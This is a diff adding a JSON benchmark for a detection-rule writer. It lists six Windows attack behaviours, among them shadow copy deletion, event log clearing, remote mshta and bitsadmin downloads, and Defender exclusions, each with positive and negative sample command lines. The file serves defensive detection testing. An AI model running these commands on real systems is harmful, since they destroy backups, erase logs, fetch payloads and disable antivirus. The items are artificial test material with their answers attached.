@@ -1,0 +1,75 @@
+{
+  "_note": "Benchmark for detection_writer.py: behaviours NOT already in detections/. Events are process_creation fields as Sigma names them. positives must alert, negatives must not.",
+  "shadow_copy_delete": {
+    "description": "Alert when someone deletes Volume Shadow Copies with vssadmin or wmic (ransomware does this before encrypting).",
+    "attack": "T1490",
+    "positives": [
+      {"Image": "C:\\Windows\\System32\\vssadmin.exe", "CommandLine": "vssadmin.exe delete shadows /all /quiet", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "User": "user01"},
+      {"Image": "C:\\Windows\\System32\\wbem\\WMIC.exe", "CommandLine": "wmic shadowcopy delete", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "User": "user01"}
+    ],
+    "negatives": [
+      {"Image": "C:\\Windows\\System32\\vssadmin.exe", "CommandLine": "vssadmin list shadows", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "User": "user01"},
+      {"Image": "C:\\Windows\\System32\\wbem\\WMIC.exe", "CommandLine": "wmic process list brief", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "User": "user01"}
+    ]
+  },
+  "event_log_clear": {
+    "description": "Alert when a Windows event log is cleared with wevtutil.",
+    "attack": "T1070",
+    "positives": [
+      {"Image": "C:\\Windows\\System32\\wevtutil.exe", "CommandLine": "wevtutil cl Security", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "User": "user01"},
+      {"Image": "C:\\Windows\\System32\\wevtutil.exe", "CommandLine": "wevtutil.exe clear-log System", "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "User": "user01"}
+    ],
+    "negatives": [
+      {"Image": "C:\\Windows\\System32\\wevtutil.exe", "CommandLine": "wevtutil qe Security /c:5 /f:text", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "User": "user01"},
+      {"Image": "C:\\Windows\\System32\\wevtutil.exe", "CommandLine": "wevtutil el", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "User": "user01"}
+    ]
+  },
+  "local_user_created": {
+    "description": "Alert when a local user account is created from the command line with net user /add.",
+    "attack": "T1136.001",
+    "positives": [
+      {"Image": "C:\\Windows\\System32\\net.exe", "CommandLine": "net user helpdesk Winter2026! /add", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "User": "user01"},
+      {"Image": "C:\\Windows\\System32\\net1.exe", "CommandLine": "C:\\Windows\\system32\\net1 user helpdesk Winter2026! /add", "ParentImage": "C:\\Windows\\System32\\net.exe", "User": "user01"}
+    ],
+    "negatives": [
+      {"Image": "C:\\Windows\\System32\\net.exe", "CommandLine": "net user", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "User": "user01"},
+      {"Image": "C:\\Windows\\System32\\net.exe", "CommandLine": "net user j.smith /domain", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "User": "user01"}
+    ]
+  },
+  "mshta_remote": {
+    "description": "Alert when mshta.exe runs an HTA script from a URL.",
+    "attack": "T1218.005",
+    "positives": [
+      {"Image": "C:\\Windows\\System32\\mshta.exe", "CommandLine": "mshta.exe http://203.0.113.7/update.hta", "ParentImage": "C:\\Windows\\explorer.exe", "User": "user01"},
+      {"Image": "C:\\Windows\\SysWOW64\\mshta.exe", "CommandLine": "\"C:\\Windows\\SysWOW64\\mshta.exe\" https://example.org/a.hta", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "User": "user01"}
+    ],
+    "negatives": [
+      {"Image": "C:\\Windows\\System32\\mshta.exe", "CommandLine": "mshta.exe \"C:\\Program Files\\Vendor\\help.hta\"", "ParentImage": "C:\\Windows\\explorer.exe", "User": "user01"},
+      {"Image": "C:\\Windows\\System32\\curl.exe", "CommandLine": "curl https://example.org/a.hta -o a.hta", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "User": "user01"}
+    ]
+  },
+  "bitsadmin_download": {
+    "description": "Alert when bitsadmin is used to download a file.",
+    "attack": "T1197",
+    "positives": [
+      {"Image": "C:\\Windows\\System32\\bitsadmin.exe", "CommandLine": "bitsadmin /transfer job1 /download /priority high http://203.0.113.7/a.exe C:\\Users\\Public\\a.exe", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "User": "user01"},
+      {"Image": "C:\\Windows\\System32\\bitsadmin.exe", "CommandLine": "bitsadmin.exe /addfile job1 https://example.org/p.dll C:\\Temp\\p.dll", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "User": "user01"}
+    ],
+    "negatives": [
+      {"Image": "C:\\Windows\\System32\\bitsadmin.exe", "CommandLine": "bitsadmin /list /allusers", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "User": "user01"},
+      {"Image": "C:\\Windows\\System32\\bitsadmin.exe", "CommandLine": "bitsadmin /info job1", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "User": "user01"}
+    ]
+  },
+  "defender_exclusion": {
+    "description": "Alert when someone adds a Microsoft Defender exclusion from PowerShell with Add-MpPreference.",
+    "attack": "T1562",
+    "positives": [
+      {"Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "CommandLine": "powershell -c Add-MpPreference -ExclusionPath C:\\Users\\Public", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "User": "user01"},
+      {"Image": "C:\\Program Files\\PowerShell\\7\\pwsh.exe", "CommandLine": "pwsh -Command \"Add-MpPreference -ExclusionProcess 'a.exe'\"", "ParentImage": "C:\\Windows\\explorer.exe", "User": "user01"}
+    ],
+    "negatives": [
+      {"Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "CommandLine": "powershell -c Get-MpPreference", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "User": "user01"},
+      {"Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "CommandLine": "powershell -c Set-MpPreference -DisableRealtimeMonitoring $false", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "User": "user01"}
+    ]
+  }
+}
